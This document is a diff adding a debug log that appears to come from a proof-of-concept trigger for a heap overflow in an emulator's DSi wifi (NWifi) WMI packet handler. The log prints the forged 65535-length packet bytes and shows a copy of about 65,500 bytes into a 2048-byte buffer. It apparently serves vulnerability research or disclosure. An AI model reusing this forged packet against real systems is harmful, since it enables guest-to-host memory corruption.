@@ -1,0 +1,28 @@
+== rindless: DSi_NWifi WMI_SendPacket heap overflow (guest -> host) ==
+
+[*] DSi constructed, NWifi at 0x620000000080, LANBuffer at 0x620000000614 (2048 bytes)
+[*] pre-reset: BootPhase=-1094795586 ConnectionStatus=BEBEBEBE
+[*] post-reset: BootPhase=0 ConnectionStatus=0
+[HC] BootPhase=0
+[*] after BMI_DONE: BootPhase=1
+[HC] BootPhase=1
+[*] after HTC setup: BootPhase=2
+[HC] BootPhase=2
+[WMI] h0=0000 len=0030 ep=0 occ=54
+[*] ConnectionStatus = 1 (connected via real WMI path)
+[*] forged WMI packet: len=65535 plen=65519 -> copy loop writes 65511 bytes into LANBuffer[2048]
+[DBG] pkt bytes: 02 00 ff ff 00 00 00 00 41 41 41 41 41 41 41 41 41 41 41 41 ff e7 aa aa 03 00 00 00 08 00
+[*] streaming the packet through the real SDIO mailbox (mailbox capacity 1536, content 0x41 wraps)
+[DBG] pkt fill: p=30 stream[26..29]=00 00 08 00
+[DBG] stream[0..29]: 02 00 ff ff 00 00 00 00 41 41 41 41 41 41 41 41 41 41 41 41 ff e7 aa aa 03 00 00 00 08 00
+[DBG] stream[20..27] (plen+h0+h1): ff e7 | aa aa 03 00 | 00 00
+[HC] BootPhase=2
+[WMI] h0=0002 len=FFFF ep=2 occ=1530
+[NSP] entered, len=65535 conn=1 mboxlevel=1530 rd=78 wr=72
+[NSP] rd=78 wr=72 occ=1530 cells[24..34]: 41 41 41 41 41 41 41 41 41 41
+[NSP] hdr=0000 type=0
+[NSP] plen=65511 vs len-16=65519
+[NSP] pre-LLC occ=1514
+[NSP] h0=0003AAAA h1=0000
+[NSP] post-LLC h1=0000 occ=1508
+[NSP] COPY LOOP: lan_len=65517 -> 65503 bytes into LANBuffer at 0x620000000614
